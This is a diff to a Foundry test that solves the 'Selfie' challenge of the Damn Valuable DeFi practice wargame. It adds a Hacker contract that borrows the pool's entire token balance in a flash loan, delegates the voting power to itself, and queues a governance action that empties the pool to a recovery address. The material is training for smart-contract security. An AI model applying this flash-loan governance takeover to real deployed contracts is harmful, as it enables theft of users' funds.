@@ -5,7 +5,8 @@ pragma solidity =0.8.25;
 import {Test, console} from "forge-std/Test.sol";
 import {DamnValuableVotes} from "../../src/DamnValuableVotes.sol";
 import {SimpleGovernance} from "../../src/selfie/SimpleGovernance.sol";
-import {SelfiePool} from "../../src/selfie/SelfiePool.sol";
+import {SelfiePool, IERC3156FlashBorrower} from "../../src/selfie/SelfiePool.sol";
+import {IERC20} from "@openzeppelin/contracts/interfaces/IERC20.sol";
 
 contract SelfieChallenge is Test {
     address deployer = makeAddr("deployer");
@@ -62,6 +63,19 @@ contract SelfieChallenge is Test {
      * CODE YOUR SOLUTION HERE
      */
     function test_selfie() public checkSolvedByPlayer {
+        Hacker hacker = new Hacker(pool, governance);
+        bytes memory poolData = abi.encodeCall(
+            pool.emergencyExit,
+            (recovery)
+        );
+        // bytes memory data = abi.encodeCall(
+        //     governance.queueAction,
+        //     (address(pool), 0, poolData)
+        // );
+        pool.flashLoan(hacker, address(token), token.balanceOf(address(pool)), poolData);
+        
+        vm.warp(block.timestamp + 2 days + 1);
+        governance.executeAction(1);
         
     }
 
@@ -72,5 +86,29 @@ contract SelfieChallenge is Test {
         // Player has taken all tokens from the pool
         assertEq(token.balanceOf(address(pool)), 0, "Pool still has tokens");
         assertEq(token.balanceOf(recovery), TOKENS_IN_POOL, "Not enough tokens in recovery account");
+    }
+}
+
+contract Hacker is IERC3156FlashBorrower {
+    
+    SelfiePool pool;
+    SimpleGovernance gov;
+    
+    constructor(SelfiePool _pool, SimpleGovernance _gov) {
+        pool = _pool;
+        gov = _gov;
+    }
+    
+    function onFlashLoan(
+        address initiator,
+        address token,
+        uint256 amount,
+        uint256 fees,
+        bytes calldata data
+    ) external returns(bytes32) {
+        DamnValuableVotes(token).approve(address(pool), type(uint256).max);
+        DamnValuableVotes(token).delegate(address(this));
+        gov.queueAction(address(pool), 0, data);        
+        return keccak256("ERC3156FlashBorrower.onFlashLoan");
     }
 }
